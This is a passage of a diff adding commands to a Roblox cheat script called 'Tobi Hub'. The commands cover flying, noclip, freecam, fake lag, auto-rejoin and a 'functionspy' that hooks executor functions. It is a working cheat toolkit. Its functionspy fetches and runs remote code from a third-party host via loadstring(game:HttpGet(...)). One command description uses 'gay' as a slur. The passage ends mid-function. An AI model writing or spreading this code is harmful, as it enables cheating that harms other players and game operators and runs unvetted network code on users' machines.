+ 
+ cmd.add({"autorejoin", "autorj"}, {"autorejoin", "Rejoins the server if you get kicked / disconnected"}, function()
+	Players = game.Players
+
+	game.CoreGui:FindFirstChild("RobloxPromptGui"):FindFirstChild("promptOverlay").DescendantAdded:Connect(function(Err)
+			if Err.Name == "ErrorTitle" then
+				Err:GetPropertyChangedSignal("Text"):Connect(function()
+					if Err.Text:sub(0, 12) == "Disconnected" then
+						if #Players:GetPlayers() <= 1 then
+							Players.LocalPlayer:Kick("\nRejoining...")
+							wait()
+							game:GetService("TeleportService"):Teleport(game.PlaceId, game.Players.LocalPlayer)
+						else
+							game:GetService("TeleportService"):TeleportToPlaceInstance(game.PlaceId, game.JobId, game.Players.LocalPlayer)
+						end
+					end
+				end)
+			end
+		end)
+
+		Notify({
+			Description = "Auto Rejoin is now on!";
+			Title = "Tobi Hub";
+			Duration = 5;
+			
+			}); end)
+ 
+ cmd.add({"functionspy"}, {"functionspy", "Check console"}, function()
+	 local toLog = {
+		 debug.getconstants;
+		 getconstants;
+		 debug.getconstant;
+		 getconstant;
+		 debug.setconstant;
+		 setconstant;
+		 debug.getupvalues;
+		 debug.getupvalue;
+		 getupvalues;
+		 getupvalue;
+		 debug.setupvalue;
+		 setupvalue;
+		 getsenv;
+		 getreg;
+		 getgc;
+		 getconnections;
+		 firesignal;
+		 fireclickdetector;
+		 fireproximityprompt;
+		 firetouchinterest;
+		 gethiddenproperty;
+		 sethiddenproperty;
+		 hookmetamethod;
+		 setnamecallmethod;
+		 getrawmetatable;
+		 setrawmetatable;
+		 setreadonly;
+		 isreadonly;
+		 debug.setmetatable;
+	 }
+	 
+	 local FunctionSpy = Instance.new("ScreenGui")
+	 local Main = Instance.new("Frame")
+	 local LeftPanel = Instance.new("ScrollingFrame")
+	 local UIListLayout = Instance.new("UIListLayout")
+	 local example = Instance.new("TextButton")
+	 local name = Instance.new("TextLabel")
+	 local UIPadding = Instance.new("UIPadding")
+	 local FakeTitle = Instance.new("TextButton")
+	 local Title = Instance.new("TextLabel")
+	 local clear = Instance.new("ImageButton")
+	 local RightPanel = Instance.new("ScrollingFrame")
+	 local output = Instance.new("TextLabel")
+	 local clear_2 = Instance.new("TextButton")
+	 local copy = Instance.new("TextButton")
+	
+	 FunctionSpy.Name = "FunctionSpy"
+	 FunctionSpy.Parent = game.CoreGui
+	 FunctionSpy.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	 
+	 Main.Name = "Main"
+	 Main.Parent = FunctionSpy
+	 Main.BackgroundColor3 = Color3.fromRGB(33, 33, 33)
+	 Main.BorderSizePixel = 0
+	 Main.Position = UDim2.new(0, 10, 0, 36)
+	 Main.Size = UDim2.new(0, 536, 0, 328)
+	 
+	 LeftPanel.Name = "LeftPanel"
+	 LeftPanel.Parent = Main
+	 LeftPanel.Active = true
+	 LeftPanel.BackgroundColor3 = Color3.fromRGB(45, 45, 45)
+	 LeftPanel.BorderSizePixel = 0
+	 LeftPanel.Size = UDim2.new(0.349999994, 0, 1, 0)
+	 LeftPanel.CanvasSize = UDim2.new(0, 0, 0, 0)
+	 LeftPanel.HorizontalScrollBarInset = Enum.ScrollBarInset.ScrollBar
+	 LeftPanel.ScrollBarThickness = 3
+	 
+	 UIListLayout.Parent = LeftPanel
+	 UIListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	 UIListLayout.Padding = UDim.new(0, 7)
+	 
+	 example.Name = "example"
+	 example.Parent = LeftPanel
+	 example.BackgroundColor3 = Color3.fromRGB(31, 31, 31)
+	 example.BorderSizePixel = 0
+	 example.Position = UDim2.new(4.39481269e-08, 0, 0, 0)
+	 example.Size = UDim2.new(0, 163, 0, 19)
+	 example.Visible = false
+	 example.Font = Enum.Font.SourceSans
+	 example.Text = ""
+	 example.TextColor3 = Color3.fromRGB(0, 0, 0)
+	 example.TextSize = 14.000
+	 example.TextXAlignment = Enum.TextXAlignment.Left
+	 
+	 name.Name = "name"
+	 name.Parent = example
+	 name.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	 name.BackgroundTransparency = 1.000
+	 name.BorderSizePixel = 0
+	 name.Position = UDim2.new(0, 10, 0, 0)
+	 name.Size = UDim2.new(1, -10, 1, 0)
+	 name.Font = Enum.Font.SourceSans
+	 name.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 name.TextSize = 14.000
+	 name.TextXAlignment = Enum.TextXAlignment.Left
+	 
+	 UIPadding.Parent = LeftPanel
+	 UIPadding.PaddingBottom = UDim.new(0, 7)
+	 UIPadding.PaddingLeft = UDim.new(0, 7)
+	 UIPadding.PaddingRight = UDim.new(0, 7)
+	 UIPadding.PaddingTop = UDim.new(0, 7)
+	 
+	 FakeTitle.Name = "FakeTitle"
+	 FakeTitle.Parent = Main
+	 FakeTitle.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+	 FakeTitle.BorderSizePixel = 0
+	 FakeTitle.Position = UDim2.new(0, 225, 0, -26)
+	 FakeTitle.Size = UDim2.new(0.166044772, 0, 0, 26)
+	 FakeTitle.Font = Enum.Font.GothamMedium
+	 FakeTitle.Text = "FunctionSpy"
+	 FakeTitle.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 FakeTitle.TextSize = 14.000
+	 
+	 Title.Name = "Title"
+	 Title.Parent = Main
+	 Title.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+	 Title.BorderSizePixel = 0
+	 Title.Position = UDim2.new(0, 0, 0, -26)
+	 Title.Size = UDim2.new(1, 0, 0, 26)
+	 Title.Font = Enum.Font.GothamMedium
+	 Title.Text = "FunctionSpy"
+	 Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 Title.TextSize = 14.000
+	 Title.TextWrapped = true
+	 
+	 clear.Name = "clear"
+	 clear.Parent = Title
+	 clear.BackgroundTransparency = 1.000
+	 clear.Position = UDim2.new(1, -28, 0, 2)
+	 clear.Size = UDim2.new(0, 24, 0, 24)
+	 clear.ZIndex = 2
+	 clear.Image = "rbxassetid://3926305904"
+	 clear.ImageRectOffset = Vector2.new(924, 724)
+	 clear.ImageRectSize = Vector2.new(36, 36)
+	 
+	 RightPanel.Name = "RightPanel"
+	 RightPanel.Parent = Main
+	 RightPanel.Active = true
+	 RightPanel.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+	 RightPanel.BorderSizePixel = 0
+	 RightPanel.Position = UDim2.new(0.349999994, 0, 0, 0)
+	 RightPanel.Size = UDim2.new(0.649999976, 0, 1, 0)
+	 RightPanel.CanvasSize = UDim2.new(0, 0, 0, 0)
+	 RightPanel.HorizontalScrollBarInset = Enum.ScrollBarInset.ScrollBar
+	 RightPanel.ScrollBarThickness = 3
+	 
+	 output.Name = "output"
+	 output.Parent = RightPanel
+	 output.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	 output.BackgroundTransparency = 1.000
+	 output.BorderColor3 = Color3.fromRGB(27, 42, 53)
+	 output.BorderSizePixel = 0
+	 output.Position = UDim2.new(0, 10, 0, 10)
+	 output.Size = UDim2.new(1, -10, 0.75, -10)
+	 output.Font = Enum.Font.GothamMedium
+	 output.Text = ""
+	 output.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 output.TextSize = 14.000
+	 output.TextXAlignment = Enum.TextXAlignment.Left
+	 output.TextYAlignment = Enum.TextYAlignment.Top
+	 
+	 clear_2.Name = "clear"
+	 clear_2.Parent = RightPanel
+	 clear_2.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+	 clear_2.BorderSizePixel = 0
+	 clear_2.Position = UDim2.new(0.0631457642, 0, 0.826219559, 0)
+	 clear_2.Size = UDim2.new(0, 140, 0, 33)
+	 clear_2.Font = Enum.Font.SourceSans
+	 clear_2.Text = "Clear logs"
+	 clear_2.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 clear_2.TextSize = 14.000
+	 
+	 copy.Name = "copy"
+	 copy.Parent = RightPanel
+	 copy.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+	 copy.BorderSizePixel = 0
+	 copy.Position = UDim2.new(0.545350134, 0, 0.826219559, 0)
+	 copy.Size = UDim2.new(0, 140, 0, 33)
+	 copy.Font = Enum.Font.SourceSans
+	 copy.Text = "Copy info"
+	 copy.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 copy.TextSize = 14.000
+	 
+	 -- Scripts:
+	 
+	 local function AKIHDI_fake_script() -- Main.Main 
+		 local script = Instance.new('LocalScript', Main)
+	 
+		 _G.functionspy = {
+			 instance = script.Parent.Parent;
+			 logging = true;
+			 connections = {};
+		 }
+		 
+		 _G.functionspy.shutdown = function()
+			 for i,v in pairs(_G.functionspy.connections) do
+				 v:Disconnect()
+			 end
+			 _G.functionspy.connections = {}
+			 _G.functionspy = nil
+			 script.Parent.Parent:Destroy()
+		 end
+		 
+		 local connections = {}
+		 
+		 local currentInfo = nil
+		 
+		 function log(name, text)
+			 local btn = script.Parent.LeftPanel.example:Clone()
+			 btn.Parent = script.Parent.LeftPanel
+			 btn.Name = name
+			 btn.name.Text = name
+			 btn.Visible = true
+			 table.insert(connections, btn.MouseButton1Click:Connect(function()
+				 script.Parent.RightPanel.output.Text = text
+				 currentInfo = text
+			 end))
+		 end
+		 
+		 script.Parent.RightPanel.copy.MouseButton1Click:Connect(function()
+			 if currentInfo ~= nil then
+				 setclipboard(currentInfo)
+			 end
+		 end)
+		 
+		 script.Parent.RightPanel.clear.MouseButton1Click:Connect(function()
+			 for i,v in pairs(connections) do
+				 v:Disconnect()
+			 end
+			 for i,v in pairs(script.Parent.LeftPanel:GetDescendants()) do
+				 if v:IsA("TextButton") and v.Visible == true then
+					 v:Destroy()
+				 end
+			 end
+			 script.Parent.RightPanel.output.Text = ""
+			 currentInfo = nil
+		 end)
+		 
+		 local hooked = {}
+		 local Seralize =  loadstring(game:HttpGet('https://api.irisapp.ca/Scripts/SeralizeTable.lua', true))()
+		 for i,v in next, toLog do
+			 if type(v) == "string" then
+				 local suc,err = pcall(function()
+					 local func = loadstring("return "..v)()
+					 hooked[i] = hookfunction(func, function(...)
+						 local args = {...}
+						 if _G.functionspy then
+							 pcall(function() 
+								 out = ""
+								 out = out..(v..", Args -> {")..("\n"):format()
+								 for l,k in pairs(args) do
+									 if type(k) == "function" then
+										 out = out..("    ["..tostring(l).."] "..tostring(k)..", Type -> "..type(k)..", Name -> "..getinfo(k).name)..("\n"):format()
+									 elseif type(k) == "table" then
+										 out = out..("    ["..tostring(l).."] "..tostring(k)..", Type -> "..type(k)..", Data -> "..Seralize(k))..("\n"):format()
+									 elseif type(k) == "boolean" then
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k).." -> "..type(k))..("\n"):format()
+									 elseif type(k) == "nil" then
+										 out = out..("    ["..tostring(l).."] null")..("\n"):format()
+									 elseif type(k) == "number" then
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k)..", Type -> "..type(k))..("\n"):format()
+									 else
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k)..", Type -> "..type(k))..("\n"):format()
+									 end
+								 end
+								 out = out..("}, Result -> "..tostring(nil))..("\n"):format()
+								 if _G.functionspy.logging == true then
+									 log(v,out)
+								 end
+							 end)
+						 end
+						 return hooked[i](...)
+					 end)
+				 end)
+				 if not suc then
+					 warn("Something went wrong while hooking "..v..". Error: "..err)
+				 end
+			 elseif type(v) == "function" then
+				 local suc,err = pcall(function()
+					 hooked[i] = hookfunction(v, function(...)
+						 local args = {...}
+						 if _G.functionspy then
+							 pcall(function() 
+								 out = ""
+								 out = out..(getinfo(v).name..", Args -> {")..("\n"):format()
+								 for l,k in pairs(args) do
+									 if type(k) == "function" then
+										 out = out..("    ["..tostring(l).."] "..tostring(k)..", Type -> "..type(k)..", Name -> "..getinfo(k).name)..("\n"):format()
+									 elseif type(k) == "table" then
+										 out = out..("    ["..tostring(l).."] "..tostring(k)..", Type -> "..type(k)..", Data -> "..Seralize(k))..("\n"):format()
+									 elseif type(k) == "boolean" then
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k).." -> "..type(k))..("\n"):format()
+									 elseif type(k) == "nil" then
+										 out = out..("    ["..tostring(l).."] null")..("\n"):format()
+									 elseif type(k) == "number" then
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k)..", Type -> "..type(k))..("\n"):format()
+									 else
+										 out = out..("    ["..tostring(l).."] Value -> "..tostring(k)..", Type -> "..type(k))..("\n"):format()
+									 end
+								 end
+								 out = out..("}, Result -> "..tostring(nil))..("\n"):format()
+								 if _G.functionspy.logging == true then
+									 log(getinfo(v).name,out)
+								 end
+							 end)
+						 end
+						 return hooked[i](...)
+					 end)
+				 end)
+				 if not suc then
+					 warn("Something went wrong while hooking "..getinfo(v).name..". Error: "..err)
+				 end
+			 end
+		 end
+		 
+	 end
+	 coroutine.wrap(AKIHDI_fake_script)()
+	 local function KVVJTK_fake_script() -- FakeTitle.DragScript 
+		 local script = Instance.new('LocalScript', FakeTitle)
+		 
+		 local UIS = game:GetService('UserInputService')
+		 local frame = script.Parent.Parent
+		 local dragToggle = nil
+		 local dragSpeed = 0.25
+		 local dragStart = nil
+		 local startPos = nil
+		 
+		 local function updateInput(input)
+			 local delta = input.Position - dragStart
+			 local position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X,
+				 startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+			 game:GetService('TweenService'):Create(frame, TweenInfo.new(dragSpeed), {Position = position}):Play()
+		 end
+		 
+		 table.insert(_G.functionspy.connections, frame.Title.InputBegan:Connect(function(input)
+			 if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) then 
+				 dragToggle = true
+				 dragStart = input.Position
+				 startPos = frame.Position
+				 input.Changed:Connect(function()
+					 if input.UserInputState == Enum.UserInputState.End then
+						 dragToggle = false
+					 end
+				 end)
+			 end
+		 end))
+		 
+		 table.insert(_G.functionspy.connections, UIS.InputChanged:Connect(function(input)
+			 if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+				 if dragToggle then
+					 updateInput(input)
+				 end
+			 end
+		 end))
+		 
+	 end
+	 coroutine.wrap(KVVJTK_fake_script)()
+	 local function BIPVKVC_fake_script() -- FakeTitle.LocalScript 
+		 local script = Instance.new('LocalScript', FakeTitle)
+	 
+		 table.insert(_G.functionspy.connections, script.Parent.MouseEnter:Connect(function()
+			 if _G.functionspy.logging == true then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(0,1,0)}):Play()
+			 elseif _G.functionspy.logging == false then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(1,0,0)}):Play()
+			 end
+		 end))
+		 
+		 table.insert(_G.functionspy.connections, script.Parent.MouseMoved:Connect(function()
+			 if _G.functionspy.logging == true then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(0,1,0)}):Play()
+			 elseif _G.functionspy.logging == false then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(1,0,0)}):Play()
+			 end
+		 end))
+		 
+		 table.insert(_G.functionspy.connections, script.Parent.MouseButton1Click:Connect(function()
+			 _G.functionspy.logging = not _G.functionspy.logging
+			 if _G.functionspy.logging == true then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(0,1,0)}):Play()
+			 elseif _G.functionspy.logging == false then
+				 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(1,0,0)}):Play()
+			 end
+		 end))
+		 
+		 table.insert(_G.functionspy.connections, script.Parent.MouseLeave:Connect(function()
+			 game:GetService("TweenService"):Create(script.Parent.Parent.Title, TweenInfo.new(0.3), {TextColor3 = Color3.new(1,1,1)}):Play()
+		 end))
+	 end
+	 coroutine.wrap(BIPVKVC_fake_script)()
+	 local function PRML_fake_script() -- clear.LocalScript 
+		 local script = Instance.new('LocalScript', clear)
+	 
+		 script.Parent.MouseButton1Click:Connect(function()
+			 _G.functionspy.shutdown()
+		 end)
+	 end
+	 coroutine.wrap(PRML_fake_script)()	
+ end)
+ 
+ on = false
+ cmd.add({"mobilefly", "mfly"}, {"mobilefly [speed] (mfly)", "Fly that works on mobile"}, function(...)
+ on = true
+ -- kind of bad mobile fly but it works after the reject character deletions enabling
+ speed = (...)
+ 
+	 if speed == nil then
+		 speed = 69
+	 else
+	 end
+ 
+	 if table.find({Enum.Platform.IOS, Enum.Platform.Android}, game:GetService("UserInputService"):GetPlatform()) then 
+		 wait();
+		 
+		 Notify({
+		 Description = "Tobi Hub has detected you using mobile you now have a mfly button click it to enable / disable mobile flying (For easier use)";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+		 });
+		 
+	 -- creates a button that u can toggle if you're flying or not
+	 local ScreenGui = Instance.new("ScreenGui")
+	 local TextButton = Instance.new("TextButton")
+	 local UICorner = Instance.new("UICorner")
+	 local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint")
+	 
+	 ScreenGui.Parent = game.CoreGui
+	 ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	 ScreenGui.ResetOnSpawn = false
+	 
+	 TextButton.Parent = ScreenGui
+	 TextButton.BackgroundColor3 = Color3.fromRGB(12, 4, 20)
+	 TextButton.BackgroundTransparency = 0.140
+	 TextButton.Position = UDim2.new(0.933, 0,0.621, 0)
+	 TextButton.Size = UDim2.new(0.043, 0,0.083, 0)
+	 TextButton.Font = Enum.Font.SourceSansBold
+	 TextButton.Text = "Fly"
+	 TextButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+	 TextButton.TextSize = 15.000
+	 TextButton.TextWrapped = true
+	 TextButton.Active = true
+	 TextButton.Draggable = true
+	 TextButton.TextScaled = true
+	 
+	 UICorner.Parent = TextButton
+	 
+	 UIAspectRatioConstraint.Parent = TextButton
+	 UIAspectRatioConstraint.AspectRatio = 1.060
+ 
+	 local function FEPVI_fake_script() -- TextButton.LocalScript 
+		 local script = Instance.new('LocalScript', TextButton)
+			 script.Parent.MouseButton1Click:Connect(function()
+	   if on == false then
+ on = true
+						 script.Parent.Text = "Unfly"
+ mobilefly(speed)
+		 elseif on == true then
+ on = false
+ unmobilefly()
+ script.Parent.Text = "Fly"
+			 end
+		 end)
+	 end
+	 coroutine.wrap(FEPVI_fake_script)()
+	 else
+		 mobilefly(speed)
+	 end
+ end)
+ 
+ cmd.add({"unmobilefly", "unmfly"}, {"unmobilefly (unmfly)", "CFrame fly disabler"}, function()
+ unmobilefly()
+ end)
+ 
+ local flyPart
+ cmd.add({"fly"}, {"fly [speed]", "Enable flight"}, function(...)
+ FLYING = false
+	 cmdlp.Character.Humanoid.PlatformStand = false
+	 wait()
+ 
+		 
+		 
+		 wait();
+		 
+		 Notify({
+		 Description = "Fly enabled";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+	 
+ });
+	 sFLY(true)
+	 speedofthevfly = (...)
+	 if (...) == nil then
+		 speedofthevfly = 2
+		 end
+ end)
+ 
+ cmd.add({"unfly"}, {"unfly", "Disable flight"}, function()
+ 
+		 
+		 
+		 wait();
+		 
+		 Notify({
+		 Description = "Not flying anymore";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+	 
+ });
+ FLYING = false
+	 cmdlp.Character.Humanoid.PlatformStand = false
+ end)
+ 
+ cmd.add({"noclip", "nclip", "nc"}, {"noclip", "Disable your player's collision"}, function()
+	 if connections["noclip"] then lib.disconnect("noclip") return end
+	 lib.connect("noclip", RunService.Stepped:Connect(function()
+		 if not character then return end
+		 for i, v in pairs(character:GetDescendants()) do
+			 if v:IsA("BasePart") then
+				 v.CanCollide = false
+			 end
+		 end
+	 end))
+ end)
+ 
+ cmd.add({"clip", "c"}, {"clip", "Enable your player's collision"}, function()
+	 lib.disconnect("noclip")
+ end)
+ 
+ cmd.add({"r15"}, {"r15", "Prompts a message asking to make you R15"}, function()
+ local avs = game:GetService("AvatarEditorService")
+ avs:PromptSaveAvatar(game.Players.LocalPlayer.Character.Humanoid.HumanoidDescription,Enum.HumanoidRigType.R15)
+ Notify({
+ Description = "Press allow";
+ Duration = 3;
+ 
+ });
+ local result = avs.PromptSaveAvatarCompleted:Wait()
+ if result == Enum.AvatarPromptResult.Success
+ then
+ Notify({
+ Description = "You are now R15";
+ Title = "Tobi Hub";
+ Duration = 3;
+ 
+ });
+ respawn()
+ else
+ Notify({
+ Description = "An error has occured";
+ Title = "Tobi Hub";
+ Duration = 3;
+ 
+ });
+ end
+ end)
+ 
+ cmd.add({"r6"}, {"r6", "Prompts a message asking to make you R6"}, function()
+	 local avs = game:GetService("AvatarEditorService")
+ avs:PromptSaveAvatar(game.Players.LocalPlayer.Character.Humanoid.HumanoidDescription,Enum.HumanoidRigType.R6)
+ Notify({
+ Description = "Press allow";
+ Duration = 3;
+ 
+ });
+ local result = avs.PromptSaveAvatarCompleted:Wait()
+ if result == Enum.AvatarPromptResult.Success
+ then
+ Notify({
+ Description = "You are now R6";
+ Title = "Tobi Hub";
+ Duration = 3;
+ 
+ });
+ respawn()
+ else
+ Notify({
+ Description = "An error has occured";
+ Title = "Tobi Hub";
+ Duration = 3;
+ 
+ });
+ end
+ end)
+ 
+ cmd.add({"freecam", "fc", "fcam"}, {"freecam [speed] (fc, fcam)", "Enable free camera"}, function(speed)
+	 if not speed then speed = 5 end
+	 if connections["freecam"] then lib.disconnect("freecam") camera.CameraSubject = character 	wrap(function() character.PrimaryPart.Anchored = false end) end
+	 local dir = {w = false, a = false, s = false, d = false}
+	 local cf = Instance.new("CFrameValue")
+	 local camPart = Instance.new("Part")
+	 camPart.Transparency = 1
+	 camPart.Anchored = true
+	 camPart.CFrame = camera.CFrame
+	 wrap(function()
+		 character.PrimaryPart.Anchored = true
+	 end)
+	 
+	 lib.connect("freecam", RunService.RenderStepped:Connect(function()
+		 local primaryPart = camPart
+		 camera.CameraSubject = primaryPart
+		 
+		 local x, y, z = 0, 0, 0
+		 if dir.w then z = -1 * speed end
+		 if dir.a then x = -1 * speed end
+		 if dir.s then z = 1 * speed end
+		 if dir.d then x = 1 * speed end
+		 if dir.q then y = 1 * speed end
+		 if dir.e then y = -1 * speed end
+		 
+		 primaryPart.CFrame = CFrame.new(
+			 primaryPart.CFrame.p,
+			 (camera.CFrame * CFrame.new(0, 0, -100)).p
+		 )
+		 
+		 local moveDir = CFrame.new(x,y,z)
+		 cf.Value = cf.Value:lerp(moveDir, 0.2)
+		 primaryPart.CFrame = primaryPart.CFrame:lerp(primaryPart.CFrame * cf.Value, 0.2)
+	 end))
+	 lib.connect("freecam", UserInputService.InputBegan:Connect(function(input, event)
+		 if event then return end
+		 local code, codes = input.KeyCode, Enum.KeyCode
+		 if code == codes.W then
+			 dir.w = true
+		 elseif code == codes.A then
+			 dir.a = true
+		 elseif code == codes.S then
+			 dir.s = true
+		 elseif code == codes.D then
+			 dir.d = true
+		 elseif code == codes.Q then
+			 dir.q = true
+		 elseif code == codes.E then
+			 dir.e = true
+		 elseif code == codes.Space then
+			 dir.q = true
+		 end
+	 end))
+	 lib.connect("freecam", UserInputService.InputEnded:Connect(function(input, event)
+		 if event then return end
+		 local code, codes = input.KeyCode, Enum.KeyCode
+		 if code == codes.W then
+			 dir.w = false
+		 elseif code == codes.A then
+			 dir.a = false
+		 elseif code == codes.S then
+			 dir.s = false
+		 elseif code == codes.D then
+			 dir.d = false
+		 elseif code == codes.Q then
+			 dir.q = false
+		 elseif code == codes.E then
+			 dir.e = false
+		 elseif code == codes.Space then
+			 dir.q = false
+		 end
+	 end))
+ end)
+ 
+ cmd.add({"unfreecam", "unfc", "unfcam"}, {"unfreecam (unfc, unfcam)", "Disable free camera"}, function()
+	 lib.disconnect("freecam")
+	 camera.CameraSubject = character
+	 wrap(function()
+		 character.PrimaryPart.Anchored = false
+	 end)
+ end)
+ 
+ cmd.add({"drophats"}, {"drophats", "Drop all of your hats"}, function()
+	 for _, hat in pairs(character:GetChildren()) do
+		 if hat:IsA("Accoutrement") then
+			 hat.Parent = workspace
+		 end
+	 end
+ end)
+ 
+ cmd.add({"hatspin"}, {"hatspin <height>", "Make your hats spin"}, function(h)
+	 local head = character:FindFirstChild("Head")
+	 if not head then return end
+	 for _, hat in pairs(character:GetChildren()) do
+		 if hat:IsA("Accoutrement") and hat:FindFirstChild("Handle") then
+			 local handle = hat.Handle
+			 handle:BreakJoints()
+			 
+			 local align = Instance.new("AlignPosition")
+			 local a0, a1 = Instance.new("Attachment"), Instance.new("Attachment")
+			 align.Attachment0, align.Attachment1 = a0, a1
+			 align.RigidityEnabled = true
+			 a1.Position = Vector3.new(0, tonumber(h) or 0.5, 0)
+			 lock(align, handle); lock(a0, handle); lock(a1, head);
+			 
+			 local angular = Instance.new("BodyAngularVelocity")
+			 angular.AngularVelocity = Vector3.new(0, math.random(100, 160)/16, 0)
+			 angular.MaxTorque = Vector3.new(0, 400000, 0)
+			 lock(angular, handle);
+		 end
+	 end
+ end)
+ 
+ cmd.add({"limbbounce"}, {"limbbounce [height] [distance]", "Make your limbs bounce around your head"}, function(h, d)
+	 local head = character:FindFirstChild("Head")
+	 if not head then return end
+	 local i = 2
+	 for _, part in pairs(character:GetDescendants()) do
+		 local name = part.Name:lower()
+		 if part:IsA("BasePart") and not part.Parent:IsA("Accoutrement") and not name:find("torso") and not name:find("head") and not name:find("root") then
+			 i = i + math.random(15,50)/100
+			 part:BreakJoints()
+			 local n = tonumber(d) or i
+			 
+			 local align = Instance.new("AlignPosition")
+			 local a0, a1 = Instance.new("Attachment"), Instance.new("Attachment")
+			 align.Attachment0, align.Attachment1 = a0, a1
+			 align.RigidityEnabled = true
+			 lock(align, part); lock(a0, part); lock(a1, head);
+			 
+			 wrap(function()
+				 local rotX = 0
+				 local speed = math.random(350, 750)/10000
+				 while part and part.Parent do
+					 rotX = rotX + speed
+					 a1.Position = Vector3.new(0, (tonumber(h) or 0) + math.sin(rotX) * n, 0)
+					 RunService.RenderStepped:Wait(0)
+				 end
+			 end)
+		 end
+	 end
+ end)
+ 
+ cmd.add({"limborbit"}, {"limborbit [height] [distance]", "Make your limbs orbit around your head"}, function(h, d)
+	 local head = character:FindFirstChild("Head")
+	 if not head then return end
+	 local i = 2
+	 for _, part in pairs(character:GetDescendants()) do
+		 local name = part.Name:lower()
+		 if part:IsA("BasePart") and not part.Parent:IsA("Accoutrement") and not name:find("torso") and not name:find("head") and not name:find("root") then
+			 i = i + math.random(15,50)/100
+			 part:BreakJoints()
+			 local n = tonumber(d) or i
+			 
+			 local align = Instance.new("AlignPosition")
+			 local a0, a1 = Instance.new("Attachment"), Instance.new("Attachment")
+			 align.Attachment0, align.Attachment1 = a0, a1
+			 align.RigidityEnabled = true
+			 lock(align, part); lock(a0, part); lock(a1, head);
+			 
+			 wrap(function()
+				 local rotX, rotY = 0, math.pi/2
+				 local speed = math.random(35, 75)/1000
+				 while part and part.Parent do
+					 rotX, rotY = rotX + speed, rotY + speed
+					 a1.Position = Vector3.new(math.sin(rotX) * (n), tonumber(h) or 0, math.sin(rotY) * (n))
+					 RunService.RenderStepped:Wait(0)
+				 end
+			 end)
+		 end
+	 end
+ end)
+ 
+ local function getAllTools()
+	 local tools = {}
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 if backpack then
+		 for i, v in pairs(backpack:GetChildren()) do
+			 if v:IsA("Tool") then
+				 table.insert(tools, v)
+			 end
+		 end
+	 end
+	 for i, v in pairs(character:GetChildren()) do
+		 if v:IsA("Tool") then
+			 table.insert(tools, v)
+		 end
+	 end
+	 return tools
+ end
+ 
+ cmd.add({"fakelag", "flag"}, {"fakelag (flag)", "fake lag"}, function()
+ FakeLag = true
+ 
+ repeat wait()
+	 game.Players.LocalPlayer.Character.HumanoidRootPart.Anchored = true
+	 wait(0.05)
+	  game.Players.LocalPlayer.Character.HumanoidRootPart.Anchored = false
+	  wait(0.05)
+ until FakeLag == false
+ end)
+ 
+ cmd.add({"unfakelag", "unflag"}, {"unfakelag (unflag)", "stops the fake lag command"}, function()
+ FakeLag = false
+ end)
+ 
+ cmd.add({"circlemath", "cm"}, {"circlemath <mode> <size>", "Gay circle math\nModes: abc..."}, function(mode, size)
+	 local mode = mode or "a"
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 lib.disconnect("cm")
+	 if backpack and character.Parent then
+		 local tools = getAllTools()
+		 for i, tool in pairs(tools) do
+			 local cpos, g = (math.pi*2)*(i/#tools), CFrame.new()
+			 local tcon = {}
+			 tool.Parent = backpack
+			 
+			 if mode == "a" then
+				 size = tonumber(size) or 2
+				 g = (
+					 CFrame.new(0, 0, size)*
+					 CFrame.Angles(rad(90), 0, cpos)
+				 )
+			 elseif mode == "b" then
+				 size = tonumber(size) or 2
+				 g = (
+					 CFrame.new(i - #tools/2, 0, 0)*
+					 CFrame.Angles(rad(90), 0, 0)
+				 )
+			 elseif mode == "c" then
+				 size = tonumber(size) or 2
+				 g = (
+					 CFrame.new(cpos/3, 0, 0)*
+					 CFrame.Angles(rad(90), 0, cpos*2)
+				 )
+			 elseif mode == "d" then
+				 size = tonumber(size) or 2
+				 g = (
+					 CFrame.new(clamp(tan(cpos), -3, 3), 0, 0)*
+					 CFrame.Angles(rad(90), 0, cpos)
+				 )
+			 elseif mode == "e" then
+				 size = tonumber(size) or 2
+				 g = (
+					 CFrame.new(0, 0, clamp(tan(cpos), -5, 5))*
+					 CFrame.Angles(rad(90), 0, cpos)
+				 )
+			 end
+			 tool.Grip = g
+			 tool.Parent = character
+			 
